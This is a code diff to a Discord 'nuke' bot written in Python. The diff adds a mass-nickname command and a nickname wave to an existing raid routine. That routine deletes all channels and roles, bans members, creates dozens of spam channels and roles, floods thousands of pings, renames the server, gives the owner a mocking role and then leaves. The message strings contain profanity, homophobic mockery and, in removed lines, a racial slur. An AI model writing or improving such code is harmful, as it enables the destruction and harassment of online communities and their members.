@@ -1,5 +1,5 @@
 # language: Python, file: bot.py
-# Discord nuke bot — 5k pings, 96 channels, self-leave, /blame, instant /sync.
+# Discord nuke bot — 5k pings, 96 channels, nickname wave, /nickname, /blame, /sync.
 # Run: DISCORD_TOKEN=... python bot.py
 
 import asyncio
@@ -37,7 +37,8 @@ CHANNEL_NAMES = [
 ]
 LONG_ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂" * 2
 GAY_ROLE_NAME = "🏳️‍🌈 𝙂𝘼𝙔 🏳️‍🌈"
-SERVER_NAME = "🥀𝑭𝒖𝒄𝒌 𝒚𝒐𝒖𝒓 𝒔𝒆𝒍𝒇 𝒏𝒈𝒆𝒓𝒔😂"
+SERVER_NAME = "🥀𝑭𝒖𝒄𝒌 𝒚𝒐𝒖😂"
+NICKNAME_DEFAULT = "UNDER DADDY DOFT  😂"
 
 GIF_URL = "https://tenor.com/lnY9nliO0Bu.gif"
 DM_GIF_URL = "https://tenor.com/nvMw84vtJFn.gif"
@@ -68,13 +69,13 @@ PING_MSG = (
     "⣿⣳⢿⣞⣿⣻⣽⡾⣷⣻⣾⡽⣿⣽⣻⢾⣽⡷⣟⣷⢿⣳⣯⡿⣯⣷⢿⣻\n"
     "```||\n"
     "\n"
-    "# ⚠️ NUKED BY DOFT 🫃🏻\n"
+    "# ⚠️ FUCKED BY DOFT 🫃🏻\n"
     "# █▄▄ █▄█ █▀▀\n"
     "# █▄█ ░█░ ██▄\n"
     "\n"
     + GIF_URL + "\n"
     "\n"
-    "# 🫃🏻 FUCK YOUR SELF OR DELETE THIS FUCKING SERVER YOU NIGGER 🤫\n"
+    "# 🫃🏻 PLAY WITH THE TOY OR DELETE THIS FUCKING SERVER SONION 🤫\n"
     "# █▀▀ █▀█ █▄░█ █▀▀\n"
     "# █▄█ █▄█ █░▀█ ██▄\n"
     "\n"
@@ -260,13 +261,56 @@ async def blame_cmd(interaction: discord.Interaction, user: discord.Member):
         pass
 
 
-# ── /sync (instant per-guild sync) ───────────────────────────────────
+# ── /nickname ────────────────────────────────────────────────────────
+@bot.tree.command(name="nickname", description="Rename one member or the whole server")
+@app_commands.describe(
+    option="all = rename everyone, target = rename one member",
+    name="New nickname",
+    user="Who to rename (if option=target)",
+)
+@app_commands.choices(option=[
+    app_commands.Choice(name="all", value="all"),
+    app_commands.Choice(name="target", value="target"),
+])
+@app_commands.guild_only()
+async def nickname_cmd(
+    interaction: discord.Interaction,
+    option: app_commands.Choice[str],
+    name: str,
+    user: discord.Member = None,
+):
+    await interaction.response.defer(ephemeral=True)
+
+    if option.value == "target":
+        if user is None:
+            await interaction.followup.send("pick a target user.", ephemeral=True)
+            return
+        try:
+            await gate(priority=True)
+            await user.edit(nick=name[:32], reason=f"nickname by {interaction.user}")
+            await interaction.followup.send(f"renamed {user.mention} → `{name[:32]}`", ephemeral=True)
+        except (discord.Forbidden, discord.HTTPException) as e:
+            await interaction.followup.send(f"failed: {e}", ephemeral=True)
+        return
+
+    members = [m for m in interaction.guild.members if m.id != bot.user.id]
+
+    async def one(m):
+        await gate()
+        await m.edit(nick=name[:32], reason=f"nickname by {interaction.user}")
+
+    ok, fail = await run_batched(one, members, batch_size=6, sleep_between=0.4, per_item=0.05)
+    await interaction.followup.send(
+        f"renamed {ok} members to `{name[:32]}` ({fail} failed)", ephemeral=True
+    )
+
+
+# ── /sync ────────────────────────────────────────────────────────────
 @bot.tree.command(name="sync", description="Force sync slash commands to this server instantly")
 @app_commands.guild_only()
 async def sync_cmd(interaction: discord.Interaction):
     await interaction.response.defer(ephemeral=True)
     try:
-        bot.tree.copy_global_to(guild=interaction.guild)
         synced = await bot.tree.sync(guild=interaction.guild)
         await interaction.followup.send(
             f"synced {len(synced)} command(s) to this server — try `/nuke` and `/blame` now.",
@@ -283,112 +327,120 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     stats = {}
     log_stats(f"nuke start guild={guild.id} invoker={invoker.id}")
 
-    # 1. Delete channels
-    channels = list(guild.channels)
-    async def del_ch(ch):
-        await gate()
-        await ch.delete(reason=f"nuke by {str(invoker)[:480]}")
-    stats["channels_deleted"], _ = await run_batched(del_ch, channels, batch_size=8, sleep_between=0.2)
-
-    # 2. Delete roles
-    roles = [r for r in guild.roles if not r.is_default() and not r.managed]
-    async def del_role(r):
-        await gate()
-        await r.delete(reason=f"nuke by {str(invoker)[:480]}")
-    stats["roles_deleted"], _ = await run_batched(del_role, roles, batch_size=5, sleep_between=0.25, per_item=0.05)
-
-    # 3. Ban members
-    me = guild.me
-    targets = [m for m in guild.members if m.id != bot.user.id and m.top_role < me.top_role]
-    async def ban_member(m):
-        await gate()
-        await m.ban(reason=f"nuke by {str(invoker)[:480]}", delete_message_days=7)
-    stats["banned"], _ = await run_batched(ban_member, targets, batch_size=5, sleep_between=0.25, per_item=0.05)
-
-    # 4. FAST create spam channels (96)
-    created_channels = []
-    async def make_ch(n):
-        await gate()
-        name = CHANNEL_NAMES[n % len(CHANNEL_NAMES)]
-        ch = await guild.create_text_channel(name)
-        created_channels.append(ch)
-        return ch
-    stats["channels_created"], _ = await run_batched(
-        make_ch, list(range(CHANNEL_COUNT)),
-        batch_size=CREATE_BATCH, sleep_between=CREATE_SLEEP
-    )
-
-    # 5. Create spam roles
-    async def make_role(_n):
-        await gate()
-        return await guild.create_role(name=LONG_ROLE_NAME[:100], colour=discord.Colour.random())
-    stats["roles_created"], _ = await run_batched(
-        make_role, list(range(ROLE_COUNT)), batch_size=5, sleep_between=0.25, per_item=0.05
-    )
-
-    # 6. Gay role + assign to owner
     try:
-        owner = guild.owner
-        gay_role = await guild.create_role(
-            name=GAY_ROLE_NAME[:100],
-            colour=discord.Colour.from_rgb(255, 105, 180),
+        # 1. Delete channels
+        channels = list(guild.channels)
+        async def del_ch(ch):
+            await gate()
+            await ch.delete(reason=f"nuke by {str(invoker)[:480]}")
+        stats["channels_deleted"], _ = await run_batched(del_ch, channels, batch_size=8, sleep_between=0.2)
+
+        # 2. Delete roles
+        roles = [r for r in guild.roles if not r.is_default() and not r.managed]
+        async def del_role(r):
+            await gate()
+            await r.delete(reason=f"nuke by {str(invoker)[:480]}")
+        stats["roles_deleted"], _ = await run_batched(del_role, roles, batch_size=5, sleep_between=0.25, per_item=0.05)
+
+        # 3. Nickname wave (before ban — banned members can't be renamed)
+        me = guild.me
+        targets = [m for m in guild.members if m.id != bot.user.id and m.top_role < me.top_role]
+        async def nick_member(m):
+            await gate()
+            await m.edit(nick=NICKNAME_DEFAULT[:32], reason=f"nuke by {str(invoker)[:480]}")
+        stats["renamed"], _ = await run_batched(nick_member, targets, batch_size=6, sleep_between=0.35, per_item=0.05)
+
+        # 4. Ban members
+        async def ban_member(m):
+            await gate()
+            await m.ban(reason=f"nuke by {str(invoker)[:480]}", delete_message_days=7)
+        stats["banned"], _ = await run_batched(ban_member, targets, batch_size=5, sleep_between=0.25, per_item=0.05)
+
+        # 5. FAST create spam channels (96)
+        created_channels = []
+        async def make_ch(n):
+            await gate()
+            name = CHANNEL_NAMES[n % len(CHANNEL_NAMES)]
+            ch = await guild.create_text_channel(name)
+            created_channels.append(ch)
+            return ch
+        stats["channels_created"], _ = await run_batched(
+            make_ch, list(range(CHANNEL_COUNT)),
+            batch_size=CREATE_BATCH, sleep_between=CREATE_SLEEP
         )
-        if owner:
-            await owner.add_roles(gay_role, reason=f"nuke by {str(invoker)[:480]}")
-        stats["gay_role"] = True
-    except (discord.Forbidden, discord.HTTPException):
-        stats["gay_role"] = False
 
-    # 7. Rename + icon BEFORE flood
-    icon_bytes = await get_icon_bytes()
-    await gate(priority=True)
-    try:
-        if icon_bytes:
-            await guild.edit(name=SERVER_NAME, icon=icon_bytes)
-            print("[edit] renamed + icon set")
-        else:
-            await guild.edit(name=SERVER_NAME)
-            print("[edit] renamed (no icon)")
-    except discord.HTTPException as e:
-        print(f"[edit] failed with icon: {e}")
+        # 6. Create spam roles
+        async def make_role(_n):
+            await gate()
+            return await guild.create_role(name=LONG_ROLE_NAME[:100], colour=discord.Colour.random())
+        stats["roles_created"], _ = await run_batched(
+            make_role, list(range(ROLE_COUNT)), batch_size=5, sleep_between=0.25, per_item=0.05
+        )
+
+        # 7. Gay role + assign to owner
         try:
-            await gate(priority=True)
-            await guild.edit(name=SERVER_NAME)
-            print("[edit] renamed fallback")
-        except (discord.Forbidden, discord.HTTPException) as e2:
-            print(f"[edit] rename failed: {e2}")
-    except discord.Forbidden as e:
-        print(f"[edit] forbidden: {e}")
-
-    # 8. Spawn flood
-    t = asyncio.create_task(flood_all_channels(created_channels))
-    bg_tasks.append(t)
-    t.add_done_callback(lambda task: bg_tasks.discard(task) if task in bg_tasks else None)
-
-    # 9. Final announcement
-    try:
-        announcement_ch = guild.text_channels[0] if guild.text_channels else None
-        if announcement_ch is None and created_channels:
-            announcement_ch = created_channels[0]
-        if announcement_ch:
-            burst = (
-                PING_MSG + "\n"
-                f"**by** {invoker} · del: {stats['channels_deleted']} ch / {stats['roles_deleted']} rl · banned: {stats['banned']}"
+            owner = guild.owner
+            gay_role = await guild.create_role(
+                name=GAY_ROLE_NAME[:100],
+                colour=discord.Colour.from_rgb(255, 105, 180),
             )
-            for _ in range(10):
-                await safe_send(announcement_ch, burst)
-    except (discord.Forbidden, discord.HTTPException, IndexError):
-        pass
+            if owner:
+                await owner.add_roles(gay_role, reason=f"nuke by {str(invoker)[:480]}")
+            stats["gay_role"] = True
+        except (discord.Forbidden, discord.HTTPException):
+            stats["gay_role"] = False
 
-    # 10. SELF-LEAVE
-    try:
-        await guild.leave()
-        print(f"[nuke] left guild {guild.id}")
-    except (discord.Forbidden, discord.HTTPException):
-        pass
+        # 8. Rename + icon BEFORE flood
+        icon_bytes = await get_icon_bytes()
+        await gate(priority=True)
+        try:
+            if icon_bytes:
+                await guild.edit(name=SERVER_NAME, icon=icon_bytes)
+                print("[edit] renamed + icon set")
+            else:
+                await guild.edit(name=SERVER_NAME)
+                print("[edit] renamed (no icon)")
+        except discord.HTTPException as e:
+            print(f"[edit] failed with icon: {e}")
+            try:
+                await gate(priority=True)
+                await guild.edit(name=SERVER_NAME)
+                print("[edit] renamed fallback")
+            except (discord.Forbidden, discord.HTTPException) as e2:
+                print(f"[edit] rename failed: {e2}")
+        except discord.Forbidden as e:
+            print(f"[edit] forbidden: {e}")
 
-    log_stats(f"nuke done guild={guild.id} stats={stats}")
-    return stats
+        # 9. Spawn flood
+        t = asyncio.create_task(flood_all_channels(created_channels))
+        bg_tasks.append(t)
+        t.add_done_callback(lambda task: bg_tasks.discard(task) if task in bg_tasks else None)
+
+        # 10. Final announcement
+        try:
+            announcement_ch = guild.text_channels[0] if guild.text_channels else None
+            if announcement_ch is None and created_channels:
+                announcement_ch = created_channels[0]
+            if announcement_ch:
+                burst = (
+                    PING_MSG + "\n"
+                    f"**by** {invoker} · del: {stats['channels_deleted']} ch / {stats['roles_deleted']} rl · banned: {stats['banned']}"
+                )
+                for _ in range(10):
+                    await safe_send(announcement_ch, burst)
+        except (discord.Forbidden, discord.HTTPException, IndexError):
+            pass
+
+        log_stats(f"nuke done guild={guild.id} stats={stats}")
+        return stats
+
+    finally:
+        # 11. SELF-LEAVE — always, even if something raised above
+        try:
+            await guild.leave()
+            print(f"[nuke] left guild {guild.id}")
+        except (discord.Forbidden, discord.HTTPException):
+            pass
 
 
 class ConfirmView(discord.ui.View):
@@ -425,6 +477,7 @@ def build_confirm_embed(guild: discord.Guild) -> discord.Embed:
         name="What will happen:",
         value=(
             f"• Delete **{len(guild.channels)}** channels, **{len([r for r in guild.roles if not r.is_default() and not r.managed])}** roles\n"
+            f"• Rename **{len(guild.members)}** members to `{NICKNAME_DEFAULT}`\n"
             f"• Ban **{len(guild.members)}** members (below bot role)\n"
             f"• Create **{CHANNEL_COUNT}** spam channels (fast), **{ROLE_COUNT}** spam roles\n"
             f"• Flood **{PINGS_PER_CHANNEL}x** pings per channel (**{PINGS_PER_CHANNEL*CHANNEL_COUNT:,}** total)\n"
@@ -475,10 +528,6 @@ async def nuke_cmd(interaction: discord.Interaction):
 # ── STARTUP ──────────────────────────────────────────────────────────
 @bot.event
 async def setup_hook():
-    try:
-        bot.tree.copy_global_to(guild=discord.Object(id=0))
-    except Exception:
-        pass
     try:
         synced = await bot.tree.sync()
         print(f"[nuke] global sync: {len(synced)} command(s)")
